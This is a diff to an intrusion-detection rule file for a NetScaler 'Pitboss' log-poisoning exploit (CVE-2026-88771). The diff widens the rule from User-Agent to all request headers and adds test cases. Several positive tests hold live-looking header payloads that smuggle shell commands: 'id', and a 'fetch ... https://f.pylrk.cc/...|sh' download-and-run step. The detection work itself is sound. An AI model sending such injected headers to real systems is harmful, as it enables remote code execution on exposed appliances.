@@ -1,7 +1,7 @@
-name: "NetScaler 871003 - Pre-Auth Pitboss Log Poisoning in User-Agent (CVE-2026-88771, critical)"
+name: "NetScaler 871003 - Pre-Auth Pitboss Log Poisoning in request headers (CVE-2026-88771, critical)"
 
 rule: >-
-  alert http $EXTERNAL_NET any -> $HOME_NET any (msg:"CYFAR EXPLOIT Citrix NetScaler Pitboss log poisoning in User-Agent"; flow:to_server,established; http.user_agent; content:"pitboss"; nocase; content:"PPE"; distance:0; nocase; content:"NSPPE"; distance:0; nocase; pcre:"/(unexpectedly(?:\s+|\+|%0[9ad]|%20)died|missed(?:\s+|\+|%0[9ad]|%20)too(?:\s+|\+|%0[9ad]|%20)many(?:\s+|\+|%0[9ad]|%20)heartbeats).*?NSPPE(?:[\x3b\x26\x7c\x60\x24]|%3b|%26|%7c|%60|%24)/i"; reference:cve,2026-88771; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/the-pitboss-pipeline-netscaler-log-poisoning-and-a-freebsd-sliver-implant.md; classtype:attempted-admin; priority:1; sid:1000871003; rev:3; metadata:created_at 2026_10_03, updated_at 2026_11_23;)
+  alert http $EXTERNAL_NET any -> $HOME_NET any (msg:"CYFAR EXPLOIT Citrix NetScaler Pitboss log poisoning in request header"; flow:to_server,established; http.header; content:"pitboss"; nocase; content:"PPE"; distance:0; nocase; content:"NSPPE"; distance:0; nocase; pcre:"/(unexpectedly(?:\s+|\+|%0[9ad]|%20)died|missed(?:\s+|\+|%0[9ad]|%20)too(?:\s+|\+|%0[9ad]|%20)many(?:\s+|\+|%0[9ad]|%20)heartbeats).*?NSPPE(?:[\x3b\x26\x7c\x60\x24]|%3b|%26|%7c|%60|%24)/i"; reference:cve,2026-88771; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/the-pitboss-pipeline-netscaler-log-poisoning-and-a-freebsd-sliver-implant.md; classtype:attempted-admin; priority:1; sid:1000871003; rev:4; metadata:created_at 2026_10_03, updated_at 2026_12_12;)
 
 tests:
   - name: "positive-captured-pattern-in-user-agent"
@@ -53,3 +53,46 @@ tests:
       port: 80
       headers:
         User-Agent: "pitboss PPE missed too many heartbeats NSPPE;id;# X"
+
+  - name: "positive-trigger-in-referer-header"
+    expected_sids: [1000871003]
+    request:
+      client_ip: 203.0.113.15
+      method: GET
+      uri: /logon/LogonPoint/index.html
+      port: 80
+      headers:
+        User-Agent: "Mozilla/5.0 (X11; Linux x86_64) Firefox/130.0"
+        Referer: 'pitboss PPE unexpectedly died NSPPE;fetch${IFS}-qo-${IFS}https://f.pylrk.cc/i77AMHeTM1Z7892K/s|sh;# X'
+
+  - name: "positive-trigger-after-browser-prefix-with-heartbeats-text"
+    expected_sids: [1000871003]
+    request:
+      client_ip: 203.0.113.15
+      method: GET
+      uri: /logon/LogonPoint/index.html
+      port: 80
+      headers:
+        User-Agent: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) pitboss PPE missed too many heartbeatsNSPPE;fetch${IFS}-qo-${IFS}https://f.pylrk.cc/i77AMHeTM1Z7892K/s|sh;# X'
+
+  - name: "negative-referer-quoting-failure-text-without-shell-metacharacter"
+    expected_sids: []
+    request:
+      client_ip: 203.0.113.15
+      method: GET
+      uri: /logon/LogonPoint/index.html
+      port: 80
+      headers:
+        User-Agent: "Mozilla/5.0 (X11; Linux x86_64) Firefox/130.0"
+        Referer: "https://wiki.example.org/netscaler/ha-notes?log=pitboss PPE unexpectedly died NSPPE status-normal"
+
+  - name: "negative-trigger-text-split-across-two-headers"
+    expected_sids: []
+    request:
+      client_ip: 203.0.113.15
+      method: GET
+      uri: /logon/LogonPoint/index.html
+      port: 80
+      headers:
+        User-Agent: "pitboss PPE unexpectedly died"
+        Referer: "https://wiki.example.org/NSPPE;notes"
